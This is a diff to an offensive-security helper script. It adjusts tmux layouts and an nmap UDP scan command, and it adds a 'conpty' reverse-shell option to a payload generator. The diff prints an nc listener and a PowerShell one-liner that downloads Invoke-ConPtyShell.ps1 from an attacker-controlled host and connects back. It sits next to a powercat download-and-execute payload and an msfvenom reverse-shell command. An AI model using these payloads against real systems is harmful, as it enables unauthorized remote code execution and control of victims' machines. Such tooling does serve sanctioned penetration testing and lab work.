@@ -238,13 +238,13 @@ launch_tmux_session() {
 
     # Layout logic
   tmux new-session -d -s "$session" -n "main" -c "$CURRENT_PROJECT"
-  tmux split-window -v -t "$session:main"  -c "$CURRENT_PROJECT"
+  tmux split-window -h -t "$session:main"  -c "$CURRENT_PROJECT"
  
   tmux new-window -d -t "$session:" -n "scans" -c "$CURRENT_PROJECT"
-  tmux split-window -v -t "$session:scans"  -c "$CURRENT_PROJECT"
+  tmux split-window -h -t "$session:scans"  -c "$CURRENT_PROJECT"
 
   tmux new-window -d -t "$session:" -n "proxy" -c "/tmp"
-  tmux split-window -v -t "$session:proxy"  -c "$CURRENT_PROJECT/tmp"
+  tmux split-window -h -t "$session:proxy"  -c "$CURRENT_PROJECT/tmp"
 
   tmux new-window -d -t "$session:" -n "vpn" -c "$HOME/Downloads"
  
@@ -445,7 +445,7 @@ scan_target() {
   if (( udp == 1 )); then
     msg_info "UDP Scan requested. Prompting for sudo..."
     msg_info '[*] Starting UDP Top 100...'
-    run_cmd sudo nmap -v -Pn -sU --top-ports 100 -v -oN "$log_dir/""$log_name""_upd-100.nmap" "$ip"
+    run_cmd sudo nmap -v -Pn -sU --top-ports 100 -oN "$log_dir/""$log_name""_upd-100.nmap" "$ip"
     msg_ok '[+] UDP Done'
   fi
 
@@ -719,6 +719,10 @@ EOF
       ;;
     powercat)
       payload="powershell -c \"IEX(New-Object System.Net.WebClient).DownloadString('http://$lhost:$DEFAULT_HTTP_PORT/powercat.ps1');powercat -c $lhost -p $lport -e cmd\""
+      ;;
+    conpty)
+      echo -e "Listener:\nstty raw -echo; (stty size; cat) | nc -lvnp $lport\n\nPayload:"
+      payload="powershell -c IEX(IWR http://$lhost:$DEFAULT_HTTP_PORT/shells/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell $lhost $lport"
       ;;
     cmd)
       echo -e "Generate Shell:\nmsfvenom -p windows/x64/shell_reverse_tcp LHOST=$lhost LPORT=$lport -f exe -o rev.exe\n\nPayload:"
